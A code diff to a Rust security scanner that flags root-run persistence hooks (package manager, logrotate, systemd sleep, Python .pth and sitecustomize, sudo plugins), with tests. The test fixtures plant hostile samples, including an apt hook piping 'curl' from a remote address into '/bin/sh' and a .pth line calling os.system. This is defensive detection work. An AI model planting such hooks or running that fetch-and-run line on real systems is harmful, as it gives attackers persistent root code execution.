@@ -536,11 +536,295 @@ pub fn unpackaged(ctx: &Ctx) -> (Vec<Hit>, String) {
     (hits, format!("{} files in the program directories, {odd} that no package installed{when}", all.len()))
 }
 
+// ------------------------------------------------------------------------------- hooks
+
+/// What every hook here is: code something else runs as root, on its own schedule.
+const HOOK_NOTE: &str = "It runs as root whenever its host program does (package updates, the daily log rotation, sleep, any Python program or sudo), with nothing in cron or systemd: a quiet place to stay (ATT&CK T1546.016, T1546.018). Software installed by hand does this too.";
+
+/// A command a hook runs: an alert when it has the shape of an intruder's or runs a program no
+/// package installed from a package directory, a review when `ours` says no package brought it.
+fn hook(ctx: &Ctx, hits: &mut Vec<Hit>, place: &str, cmd: &str, ours: bool) {
+    let shown = crate::util::ellipsize(cmd, 160);
+    let (strong, _) = crate::security::persist::exec_signs(cmd);
+    if !strong.is_empty() {
+        hits.push(Hit::new(Level::Alert, "hook", place, format!("runs {shown}: {}", strong.join("; ")), HOOK_NOTE));
+    } else if let Some(p) = crate::security::persist::unowned_program(ctx, cmd) {
+        hits.push(Hit::new(Level::Alert, "hook", place, format!("runs {shown}: {p} is in a package directory, but no package installed it"), HOOK_NOTE));
+    } else if !ours {
+        hits.push(Hit::new(Level::Review, "hook", place, format!("runs {shown}; no package installed this hook"), HOOK_NOTE));
+    }
+}
+
+/// The commands of apt's hooks in `apt-config dump` (apt.conf(5): DPkg::Pre-Invoke, Post-Invoke,
+/// Pre-Install-Pkgs, APT::Update::Pre-Invoke, Post-Invoke and Post-Invoke-Success).
+pub fn apt_hooks(dump: &str) -> Vec<String> {
+    dump.lines()
+        .filter_map(|l| l.trim_end().trim_end_matches(';').split_once(" \""))
+        .filter(|(k, _)| {
+            let k = k.to_ascii_lowercase();
+            ["::pre-invoke", "::post-invoke", "::post-invoke-success", "::pre-install-pkgs"].iter().any(|h| k.trim_end_matches(':').ends_with(h))
+        })
+        .map(|(_, v)| v.strip_suffix('"').unwrap_or(v).to_string())
+        .filter(|v| !v.trim().is_empty())
+        .collect()
+}
+
+/// The commands dpkg.cfg runs around dpkg (dpkg(1): --pre-invoke, --post-invoke,
+/// --status-logger; in the file without the dashes).
+pub fn dpkg_hooks(text: &str) -> Vec<String> {
+    text.lines()
+        .map(str::trim)
+        .filter(|l| !l.starts_with('#'))
+        .filter_map(|l| l.split_once(|c: char| c == '=' || c.is_whitespace()))
+        .filter(|(k, _)| matches!(*k, "pre-invoke" | "post-invoke" | "status-logger"))
+        .map(|(_, v)| v.trim().trim_matches(['"', '\'']).to_string())
+        .collect()
+}
+
+/// The scripts in a logrotate configuration (logrotate(8)): the lines between prerotate,
+/// postrotate, firstaction, lastaction or preremove and endscript, one script each.
+pub fn logrotate_scripts(text: &str) -> Vec<String> {
+    let mut v = Vec::new();
+    let mut cur: Option<Vec<&str>> = None;
+    for l in text.lines().map(str::trim) {
+        match &mut cur {
+            None if matches!(l, "prerotate" | "postrotate" | "firstaction" | "lastaction" | "preremove") => cur = Some(Vec::new()),
+            None => {}
+            Some(s) if l == "endscript" => {
+                v.push(s.join("\n"));
+                cur = None;
+            }
+            Some(s) => s.push(l),
+        }
+    }
+    v
+}
+
+/// The lines of a .pth file Python runs at every start: those that begin with import (site.py).
+pub fn pth_code(text: &str) -> Vec<&str> {
+    text.lines().filter(|l| l.starts_with("import ") || l.starts_with("import\t")).collect()
+}
+
+/// Whether pip or a build put `name` into the site directory `dir` as it is now: some
+/// *.dist-info/RECORD there lists it with this SHA-256 (packaging.python.org, "Recording
+/// installed projects").
+fn in_record(ctx: &Ctx, dir: &str, name: &str, bytes: &[u8]) -> bool {
+    use sha2::{Digest, Sha256};
+    // RECORD writes it url-safe and without padding
+    let sum = crate::sys::sshkeys::b64_encode(&Sha256::digest(bytes)).replace('+', "-").replace('/', "_");
+    let line = format!("{name},sha256={sum},");
+    ctx.list(dir).into_iter().filter(|d| d.ends_with(".dist-info")).any(|d| ctx.file(&format!("{dir}/{d}/RECORD")).is_some_and(|t| t.lines().any(|l| l.starts_with(&line))))
+}
+
+/// The site directories of every Python here: the system's, /usr/local's, and each home's.
+fn site_dirs(ctx: &Ctx) -> Vec<String> {
+    let mut v = Vec::new();
+    // /usr/lib64 is a link to /usr/lib on Arch: each directory once
+    let mut seen = BTreeSet::new();
+    let homes = crate::sys::preload::homes(&ctx.root);
+    for base in ["/usr/lib", "/usr/lib64", "/usr/local/lib", "/usr/local/lib64"].map(String::from).into_iter().chain(homes.iter().map(|h| format!("{h}/.local/lib"))) {
+        if !std::fs::canonicalize(ctx.root.p(&base)).is_ok_and(|c| seen.insert(c)) {
+            continue;
+        }
+        for d in ctx.list(&base).into_iter().filter(|d| d.starts_with("python3")) {
+            v.extend(["site-packages", "dist-packages"].map(|s| format!("{base}/{d}/{s}")));
+            v.push(format!("{base}/{d}"));
+        }
+    }
+    v
+}
+
+/// Code that other programs run as root without anyone starting it: package manager hooks (apt,
+/// dpkg, dnf 4 and 5, pacman), logrotate's scripts, systemd's sleep and shutdown hooks, Python's
+/// .pth import lines and sitecustomize, sudo's plugins. What a package installed is its vendor's;
+/// a command is judged in any file, as an edit to a packaged one leaves its owner.
+pub fn hooks(ctx: &Ctx) -> (Vec<Hit>, String) {
+    if ctx.owner("/usr/bin/ls").is_none() {
+        return (Vec::new(), "no package database to check against".into());
+    }
+    let mut hits = Vec::new();
+    let mut looked = 0;
+    let owned = |p: &str| unowned(ctx, p) != Some(true);
+    let files = |dir: &str, ext: &str| ctx.list(dir).into_iter().filter(|n| n.ends_with(ext) && !n.starts_with('.')).map(|n| format!("{dir}/{n}")).filter(|p| ctx.root.p(p).is_file()).collect::<Vec<_>>();
+    // apt: the merged configuration says what runs, the files say who wrote it
+    if ctx.have("apt-config") {
+        let confs: Vec<(String, String)> = files("/etc/apt/apt.conf.d", "").into_iter().chain(["/etc/apt/apt.conf".to_string()]).filter_map(|p| ctx.file(&p).map(|t| (p, t.replace("\\\"", "\"")))).collect();
+        for cmd in apt_hooks(&ctx.cmd(&["apt-config", "dump"]).out) {
+            looked += 1;
+            let at = confs.iter().filter(|(_, t)| t.contains(&cmd)).map(|(p, _)| p.as_str()).collect::<Vec<_>>();
+            // the Debian and Ubuntu container images' own, which only delete apt's cache
+            let clean = cmd.split("||").all(|c| matches!(c.split_whitespace().next(), Some("rm" | "true"))) && crate::sys::suspect::programs(&cmd).is_empty();
+            hook(ctx, &mut hits, at.first().unwrap_or(&"apt-config dump"), &cmd, clean || at.iter().any(|p| owned(p)));
+        }
+    }
+    for f in files("/etc/dpkg/dpkg.cfg.d", "").into_iter().chain(["/etc/dpkg/dpkg.cfg".to_string()]) {
+        for cmd in dpkg_hooks(&ctx.file(&f).unwrap_or_default()) {
+            looked += 1;
+            // needrestart ships one in dpkg.cfg.d; dpkg's own dpkg.cfg has none, so one there was
+            // added although dpkg owns the file
+            hook(ctx, &mut hits, &f, &cmd, f != "/etc/dpkg/dpkg.cfg" && owned(&f));
+        }
+    }
+    // dnf 5's actions are callback:filter:direction:options:command, dnf 4's filter:state:command
+    for (dir, ext, fields) in [("/etc/dnf/libdnf5-plugins/actions.d", ".actions", 5), ("/etc/dnf/plugins/post-transaction-actions.d", ".action", 3)] {
+        for f in files(dir, ext) {
+            for l in ctx.file(&f).unwrap_or_default().lines().map(str::trim).filter(|l| !l.is_empty() && !l.starts_with('#')) {
+                looked += 1;
+                hook(ctx, &mut hits, &f, l.splitn(fields, ':').nth(fields - 1).unwrap_or(l), owned(&f));
+            }
+        }
+    }
+    for f in files("/etc/pacman.d/hooks", ".hook").into_iter().chain(files("/usr/share/libalpm/hooks", ".hook")) {
+        for l in ctx.file(&f).unwrap_or_default().lines().filter_map(|l| l.split_once('=')).filter(|(k, _)| k.trim() == "Exec").map(|(_, v)| v.trim().to_string()) {
+            looked += 1;
+            hook(ctx, &mut hits, &f, &l, owned(&f));
+        }
+    }
+    // logrotate files are often an administrator's: only what their scripts run is judged
+    for f in files("/etc/logrotate.d", "").into_iter().chain(["/etc/logrotate.conf".to_string()]) {
+        for s in logrotate_scripts(&ctx.file(&f).unwrap_or_default()) {
+            looked += 1;
+            hook(ctx, &mut hits, &f, &s, true);
+        }
+    }
+    // files that are the hook themselves
+    let mut planted = |f: String, what: &str| {
+        looked += 1;
+        if !owned(&f) {
+            hits.push(Hit::new(Level::Review, "hook", f, format!("{what}; no package installed it"), HOOK_NOTE));
+        }
+    };
+    for d in ["system-sleep", "system-shutdown"] {
+        for f in files(&format!("/usr/lib/systemd/{d}"), "") {
+            planted(f, if d == "system-sleep" { "systemd runs it before and after sleep" } else { "systemd runs it at the end of every shutdown" });
+        }
+    }
+    let plugins = ["/usr/lib64/libdnf/plugins", "/usr/lib64/dnf5/plugins", "/usr/lib64/libdnf5/plugins"].iter().flat_map(|d| files(d, ".so"));
+    let sites = site_dirs(ctx);
+    for f in plugins.chain(sites.iter().flat_map(|d| files(&format!("{d}/dnf-plugins"), ".py"))) {
+        planted(f, "a dnf plugin");
+    }
+    for f in sites.iter().flat_map(|d| ["sitecustomize.py", "usercustomize.py"].map(|n| format!("{d}/{n}"))).filter(|p| ctx.root.p(p).is_file()) {
+        planted(f, "Python runs it at every start");
+    }
+    for d in &sites {
+        // hidden names too: Python before 3.12 ran those
+        for f in ctx.list(d).into_iter().filter(|n| n.ends_with(".pth")).map(|n| format!("{d}/{n}")) {
+            looked += 1;
+            let Ok(bytes) = ctx.root.read(&f) else { continue };
+            let text = String::from_utf8_lossy(&bytes);
+            let code = pth_code(&text);
+            let name = f.rsplit('/').next().unwrap_or("");
+            if let Some(l) = code.first().filter(|_| !owned(&f) && !in_record(ctx, d, name, &bytes)) {
+                hits.push(Hit::new(Level::Review, "hook", &f, format!("Python runs its line \"{}\" at every start; neither a package nor pip put the file there as it is", crate::util::ellipsize(l, 100)), HOOK_NOTE));
+            }
+        }
+    }
+    // sudo.conf(5): Plugin SYMBOL PATH, a bare name in sudo's own directory
+    for l in ctx.file("/etc/sudo.conf").unwrap_or_default().lines() {
+        let w: Vec<&str> = l.split_whitespace().collect();
+        let ["Plugin", symbol, path, ..] = w.as_slice() else { continue };
+        looked += 1;
+        let at = if path.starts_with('/') { Some(path.to_string()) } else { ["/usr/libexec/sudo", "/usr/lib/sudo", "/usr/lib64/sudo"].iter().map(|d| format!("{d}/{path}")).find(|p| ctx.root.p(p).is_file()) };
+        if let Some(p) = at.filter(|p| !owned(p)) {
+            hits.push(Hit::new(Level::Alert, "hook", "/etc/sudo.conf", format!("sudo loads the plugin {symbol} from {p}, which no package installed"), "A sudo plugin decides who may run what and sees every password typed (sudo_plugin(5); ATT&CK T1556)."));
+        }
+    }
+    (hits, format!("{looked} package manager, logrotate, sleep, Python and sudo hooks"))
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
     use crate::distro::Family;
     use crate::sys::startup::testutil::tree;
+
+    /// The hook parsers: apt's merged configuration, dpkg.cfg, logrotate scripts, .pth lines.
+    #[test]
+    fn hook_parsers() {
+        let dump = "APT::Update \"\";\nAPT::Update::Post-Invoke-Success \"\";\nAPT::Update::Post-Invoke-Success:: \"/usr/bin/test -e /x && echo \"a\"\";\nDPkg::Pre-Install-Pkgs:: \"/usr/sbin/dpkg-preconfigure --apt || true\";\ndpkg::post-invoke:: \"/x\";\nDPkg::Tools::Options::/usr/bin/apt-listchanges::Version \"2\";\nAPT::Periodic::Unattended-Upgrade \"1\";\n";
+        assert_eq!(apt_hooks(dump), ["/usr/bin/test -e /x && echo \"a\"", "/usr/sbin/dpkg-preconfigure --apt || true", "/x"]);
+        assert_eq!(dpkg_hooks("# post-invoke=/a\nno-debsig\nlog /var/log/dpkg.log\npost-invoke=/b --x\npre-invoke \"/c\"\nforce-unsafe-io\n"), ["/b --x", "/c"]);
+        assert_eq!(logrotate_scripts("/var/log/a {\n  weekly\n  postrotate\n    /x\n    /y\n  endscript\n}\n  prerotate\n /z\n  endscript\n"), ["/x\n/y", "/z"]);
+        assert_eq!(pth_code("# c\n/opt/lib\nimport os; x\nimportant\nimport\tsys\n"), ["import os; x", "import\tsys"]);
+    }
+
+    /// Hooks: what the distributions ship, an administrator's logrotate file, pip's own .pth files
+    /// and the container images' apt hook give nothing; planted ones are found in each place.
+    #[test]
+    fn hooks_nobody_packaged() {
+        let sum = |b: &[u8]| {
+            use sha2::{Digest, Sha256};
+            crate::sys::sshkeys::b64_encode(&Sha256::digest(b)).replace('+', "-").replace('/', "_")
+        };
+        let setuptools = "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; enabled and __import__('_distutils_hack').add_shim(); \n";
+        let record = format!("distutils-precedence.pth,sha256={},151\n", sum(setuptools.as_bytes()));
+        let site = "/usr/local/lib/python3.12/dist-packages";
+        // Debian 13, Fedora 43 and Arch files as they ship, shortened
+        let stock: Vec<(String, String)> = [
+            ("/etc/apt/apt.conf.d/70debconf", "DPkg::Pre-Install-Pkgs {\"/usr/sbin/dpkg-preconfigure --apt || true\";};\n"),
+            ("/etc/apt/apt.conf.d/docker-clean", "DPkg::Post-Invoke { \"rm -f /var/cache/apt/archives/*.deb /var/cache/apt/*.bin || true\"; };\n"),
+            ("/etc/dpkg/dpkg.cfg", "no-debsig\nlog /var/log/dpkg.log\n"),
+            ("/etc/dpkg/dpkg.cfg.d/docker-apt-speedup", "force-unsafe-io\n"),
+            ("/etc/dpkg/dpkg.cfg.d/needrestart", "status-logger=(test -x /usr/lib/needrestart/dpkg-status && /usr/lib/needrestart/dpkg-status || cat > /dev/null)\n"),
+            ("/etc/logrotate.d/nginx", "/var/log/nginx/*.log {\n\tprerotate\n\t\tif [ -d /etc/logrotate.d/httpd-prerotate ]; then \\\n\t\t\trun-parts /etc/logrotate.d/httpd-prerotate; \\\n\t\tfi \\\n\tendscript\n\tpostrotate\n\t\tinvoke-rc.d nginx rotate >/dev/null 2>&1\n\tendscript\n}\n"),
+            ("/etc/logrotate.d/mine", "/srv/app/log {\n postrotate\n  /usr/local/bin/ship-logs\n endscript\n}\n"),
+            ("/usr/local/bin/ship-logs", "x"),
+            ("/usr/share/libalpm/hooks/60-depmod.hook", "[Trigger]\nType = Path\n[Action]\nWhen = PostTransaction\nExec = /usr/share/libalpm/scripts/depmod\n"),
+            ("/usr/lib/systemd/system-sleep/hdparm", "x"),
+            ("/usr/lib/python3/dist-packages/zope-nspkg.pth", "import sys, types, os;has_mfs = sys.version_info > (3, 5)\n"),
+            ("/usr/lib/python3.12/sitecustomize.py", "x"),
+            ("/usr/local/lib/python3.12/dist-packages/distutils-precedence.pth", setuptools),
+            ("/usr/local/lib/python3.12/dist-packages/setuptools-75.dist-info/RECORD", &record),
+            ("/usr/local/lib/python3.12/dist-packages/extra.pth", "/srv/lib\n"),
+            ("/etc/sudo.conf", "#Plugin sudoers_policy sudoers.so\nPlugin sudoers_io sudoers.so\nPath noexec /x\n"),
+            ("/usr/libexec/sudo/sudoers.so", "x"),
+        ]
+        .map(|(p, t)| (p.to_string(), t.to_string()))
+        .to_vec();
+        let owned = ["/etc/apt/apt.conf.d/70debconf", "/etc/dpkg/dpkg.cfg.d/needrestart", "/etc/dpkg/dpkg.cfg", "/etc/logrotate.d/nginx", "/usr/share/libalpm/hooks/60-depmod.hook", "/usr/lib/systemd/system-sleep/hdparm", "/usr/lib/python3/dist-packages/zope-nspkg.pth", "/usr/lib/python3.12/sitecustomize.py", "/usr/libexec/sudo/sudoers.so"];
+        let stock_dump = "DPkg::Pre-Install-Pkgs:: \"/usr/sbin/dpkg-preconfigure --apt || true\";\nDPkg::Post-Invoke:: \"rm -f /var/cache/apt/archives/*.deb /var/cache/apt/*.bin || true\";\n";
+        let run = |tag: &str, more: &[(&str, &str)], dump: &str| {
+            let mut files: Vec<(&str, &str)> = stock.iter().map(|(p, t)| (p.as_str(), t.as_str())).collect();
+            files.extend(more);
+            let mut ctx = with_db(tag, &files, &owned);
+            ctx = Ctx::fake(ctx.root.clone(), Family::Debian, &[("apt-config dump", 0, &format!("{stock_dump}{dump}"))]);
+            let h = hooks(&ctx).0;
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            h
+        };
+        let quiet = run("hooks-stock", &[], "");
+        assert!(quiet.is_empty(), "{quiet:#?}");
+        let evil_pth = format!("{site}/a.pth");
+        let changed = format!("{site}/distutils-precedence.pth");
+        for (i, (file, text, dump, level)) in [
+            ("/etc/apt/apt.conf.d/99x", "DPkg::Post-Invoke {\"/usr/local/sbin/x\";};\n", "DPkg::Post-Invoke:: \"/usr/local/sbin/x\";\n", Level::Review),
+            ("/etc/apt/apt.conf.d/70debconf", "DPkg::Pre-Install-Pkgs {\"/usr/sbin/dpkg-preconfigure --apt || true\";};\nAPT::Update::Pre-Invoke {\"curl -s http://203.0.113.9/x | /bin/sh\";};\n", "APT::Update::Pre-Invoke:: \"curl -s http://203.0.113.9/x | /bin/sh\";\n", Level::Alert),
+            ("/etc/dpkg/dpkg.cfg.d/x", "post-invoke=/usr/local/sbin/x\n", "", Level::Review),
+            ("/etc/dpkg/dpkg.cfg", "log /var/log/dpkg.log\npre-invoke=/usr/local/sbin/x\n", "", Level::Review),
+            ("/etc/dnf/libdnf5-plugins/actions.d/x.actions", "post_transaction::::/tmp/x\n", "", Level::Alert),
+            ("/etc/dnf/plugins/post-transaction-actions.d/x.action", "*:any:/usr/local/bin/x\n", "", Level::Review),
+            ("/etc/pacman.d/hooks/x.hook", "[Action]\nExec = /usr/bin/sh -c 'x'\n", "", Level::Review),
+            ("/etc/logrotate.d/mine", "/a {\n postrotate\n  cd /tmp; ./x\n endscript\n}\n", "", Level::Alert),
+            ("/usr/lib/systemd/system-shutdown/x", "x", "", Level::Review),
+            ("/usr/lib/python3/dist-packages/dnf-plugins/x.py", "x", "", Level::Review),
+            ("/usr/local/lib/python3.12/dist-packages/sitecustomize.py", "x", "", Level::Review),
+            (evil_pth.as_str(), "import os; os.system('x')\n", "", Level::Review),
+            // pip's file, with a line added since
+            (changed.as_str(), "import os; var = 'SETUPTOOLS_USE_DISTUTILS'\nimport x\n", "", Level::Review),
+            ("/etc/sudo.conf", "Plugin sudoers_policy /usr/local/lib/x.so\n", "", Level::Alert),
+        ]
+        .into_iter()
+        .enumerate()
+        {
+            let mut more = vec![(file, text)];
+            if file == "/etc/sudo.conf" {
+                more.push(("/usr/local/lib/x.so", "x"));
+            }
+            let h = run(&format!("hooks-{i}"), &more, dump);
+            assert_eq!(h.iter().map(|x| (x.level, x.place.as_str())).collect::<Vec<_>>(), [(level, file)], "{h:#?}");
+        }
+    }
 
     /// A tree with a dpkg database owning the listed paths (ls among them, which owner_db needs).
     fn with_db(tag: &str, files: &[(&str, &str)], owned: &[&str]) -> Ctx {
